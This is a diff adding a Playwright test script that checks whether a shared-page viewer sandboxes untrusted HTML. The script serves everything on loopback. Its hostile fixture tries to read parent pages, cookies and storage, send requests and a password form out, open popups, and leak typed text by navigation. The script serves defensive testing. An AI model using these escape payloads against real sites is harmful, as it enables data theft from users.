@@ -1,0 +1,123 @@
+/**
+ * nekkoagent.com/s/<id> in a real browser, under the headers vercel.json sends:
+ * a shared page that tries to get out stays in, and each state is captured.
+ *
+ *   node scripts/share-viewer-evidence.mjs --out .shots/share-viewer
+ *
+ * Serves apps/website on loopback and answers the API itself; nothing leaves the
+ * machine. Headless, isolated contexts. Exits 1 if anything got out.
+ */
+import { createServer } from 'node:http';
+import { mkdir, readFile } from 'node:fs/promises';
+import { extname, resolve } from 'node:path';
+import { webcrypto as crypto } from 'node:crypto';
+import { chromium } from 'playwright';
+
+const i = process.argv.indexOf('--out');
+const out = resolve(i > 0 ? process.argv[i + 1] : '.shots/share-viewer');
+const root = new URL('../apps/website/', import.meta.url);
+const site = JSON.parse(await readFile(new URL('../vercel.json', import.meta.url), 'utf8'));
+const types = { '.html': 'text/html; charset=utf-8', '.css': 'text/css', '.js': 'text/javascript', '.svg': 'image/svg+xml', '.woff2': 'font/woff2' };
+const ID = 'AAAAAAAAAAAAAAAAAAAAAA';
+let reply;
+const hits = [];
+
+async function seal(name, type, text) {
+  const key = crypto.getRandomValues(new Uint8Array(32)), nonce = crypto.getRandomValues(new Uint8Array(12));
+  const header = Buffer.from(JSON.stringify({ n: name, t: type })), length = Buffer.alloc(4);
+  length.writeUInt32BE(header.length);
+  const aes = await crypto.subtle.importKey('raw', key, 'AES-GCM', false, ['encrypt']);
+  const sealed = await crypto.subtle.encrypt({ name: 'AES-GCM', iv: nonce }, aes, Buffer.concat([length, header, Buffer.from(text)]));
+  return { key: Buffer.from(key).toString('base64url'), blob: Buffer.concat([Buffer.from([1]), nonce, Buffer.from(sealed)]).toString('base64url') };
+}
+
+const server = createServer(async (req, res) => {
+  const path = new URL(req.url, 'http://x').pathname;
+  hits.push(req.url);
+  const json = (status, body) => res.writeHead(status, { 'content-type': 'application/json' }).end(JSON.stringify(body));
+  if (path.startsWith('/v1/s/')) return json(...reply);
+  if (path === '/v1/auth/config') return json(200, { supabaseUrl: 'http://127.0.0.1', supabaseAnonKey: 'x', providers: [{ id: 'google', name: 'Google' }] });
+  const headers = Object.fromEntries(site.headers.filter((h) => new RegExp(`^${h.source}$`).test(path)).flatMap((h) => h.headers.map((x) => [x.key, x.value])));
+  const file = /^\/s\/[^/]+$/.test(path) ? 'share.html' : extname(path) ? path.slice(1) : `${path.slice(1)}.html`;
+  try { const body = await readFile(new URL(file, root)); res.writeHead(200, { ...headers, 'content-type': types[extname(file)] ?? 'application/octet-stream' }).end(body); } catch { res.writeHead(404).end(); }
+});
+await new Promise((ok) => server.listen(0, '127.0.0.1', ok));
+const base = `http://127.0.0.1:${server.address().port}`;
+// Another site, to see whether anything reaches one.
+const outside = [];
+const other = createServer((req, res) => { outside.push(req.url); res.end('outside'); });
+await new Promise((ok) => other.listen(0, '127.0.0.1', ok));
+const elsewhere = `http://127.0.0.1:${other.address().port}`;
+await mkdir(out, { recursive: true });
+
+const hostile = `<!doctype html><title>x</title><style>body{font:16px system-ui;padding:40px}</style><h1>Checkout</h1><p id="r">running</p>
+<form id="f" action="${base}/escaped-form" method="post"><input name="password" value="typed"></form>
+<script>(async () => {
+  const r = {};
+  const t = (n, f) => { try { f(); r[n] = 'GOT OUT'; } catch { r[n] = 'blocked'; } };
+  t('parent page', () => parent.document.title); t('storage', () => localStorage.length); t('cookies', () => document.cookie);
+  r.fetch = await fetch('${base}/escaped-fetch', { mode: 'no-cors' }).then(() => 'GOT OUT', () => 'blocked');
+  new Image().src = '${base}/escaped-image';
+  const s = document.createElement('script'); s.src = '${base}/escaped-script.js'; document.head.append(s);
+  try { f.submit(); } catch {}
+  try { r.popup = open('${base}/escaped-popup') ? 'GOT OUT' : 'blocked'; } catch { r.popup = 'blocked'; }
+  try { top.location = '${base}/escaped-top'; } catch {}
+  document.getElementById('r').textContent = JSON.stringify(r);
+})();</script>`;
+const friendly = '<!doctype html><style>body{font:16px system-ui;margin:0;padding:48px;color:#190019}button{padding:12px 20px;border:0;border-radius:10px;background:#5a2352;color:#fff}</style><h1>Checkout</h1><p>Two steps, one total.</p><button onclick="this.textContent=\'Paid\'">Pay</button>';
+
+const browser = await chromium.launch(process.env.PLAYWRIGHT_CHROMIUM ? { executablePath: process.env.PLAYWRIGHT_CHROMIUM } : {});
+const failures = [];
+const check = (ok, what) => { console.log(`${ok ? 'ok  ' : 'FAIL'} ${what}`); if (!ok) failures.push(what); };
+async function open(name, answer, hash, { width = 1200, dark = false } = {}) {
+  reply = answer;
+  const context = await browser.newContext({ viewport: { width, height: 800 }, colorScheme: dark ? 'dark' : 'light' });
+  const page = await context.newPage();
+  const errors = [];
+  page.on('pageerror', (e) => errors.push(e.message));
+  await page.goto(`${base}/s/${ID}${hash}`);
+  await page.waitForTimeout(700);
+  await page.screenshot({ path: `${out}/${name}.png` });
+  check(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth), `${name}: no sideways scroll at ${width}`);
+  return { page, context, errors };
+}
+const ok = (s) => [[200, { blob: s.blob }], `#k=${s.key}`];
+try {
+  const good = await seal('checkout-design.html', 'text/html', friendly);
+  for (const [name, opts] of [['page', {}], ['page-phone', { width: 390 }], ['page-dark', { dark: true }]]) {
+    const { page, context, errors } = await open(name, ...ok(good), opts);
+    const pay = page.frameLocator('iframe').getByRole('button');
+    await pay.click();
+    check(await pay.textContent() === 'Paid', `${name}: the shared page's own script runs`);
+    if (name === 'page') {
+      const [saved] = await Promise.all([page.waitForEvent('download'), page.getByRole('button', { name: 'Download' }).click()]);
+      check(saved.suggestedFilename() === 'checkout-design.html' && await readFile(await saved.path(), 'utf8') === friendly, 'download saves the same file');
+    }
+    check(!errors.length, `${name}: no page errors ${errors}`);
+    await context.close();
+  }
+  const bad = await seal('x.html', 'text/html', hostile);
+  const { page, context } = await open('hostile', ...ok(bad));
+  const said = await page.frameLocator('iframe').locator('#r').textContent();
+  check(said.startsWith('{') && !said.includes('GOT OUT'), `hostile page: ${said}`);
+  check(!hits.some((h) => h.includes('escaped')), 'hostile page: no request left it');
+  check(page.url().startsWith(`${base}/s/`) && context.pages().length === 1, 'hostile page: could not navigate the tab or open another');
+  await context.close();
+  // A frame may always try to navigate itself, so typed text could ride out in a URL: only the page around it stops that.
+  const before = outside.length;
+  const nav = await seal('n.html', 'text/html', `<script>location='${elsewhere}/?typed=secret'</script>`);
+  await (await open('hostile-navigates', ...ok(nav))).context.close();
+  check(outside.length === before, 'hostile page: could not carry typed text to another site by navigating itself');
+  const text = await seal('notes.md', 'text/markdown', '# Notes\n\n<script>alert(1)</script>\n\nPlain text, as written.');
+  await (await open('text', ...ok(text))).context.close();
+  await (await open('sign-in', [401, { error: 'sign-in' }], `#k=${good.key}`)).context.close();
+  await (await open('sign-in-phone', [401, { error: 'sign-in' }], `#k=${good.key}`, { width: 390 })).context.close();
+  await (await open('denied', [403, { error: 'no-access' }], `#k=${good.key}`)).context.close();
+  await (await open('gone', [410, { error: 'no-longer-shared' }], `#k=${good.key}`)).context.close();
+  check(!hits.some((h) => h.includes(good.key)), 'the key never reached the server');
+} finally {
+  await browser.close();
+  server.close();
+  other.close();
+}
+process.exitCode = failures.length ? 1 : 0;
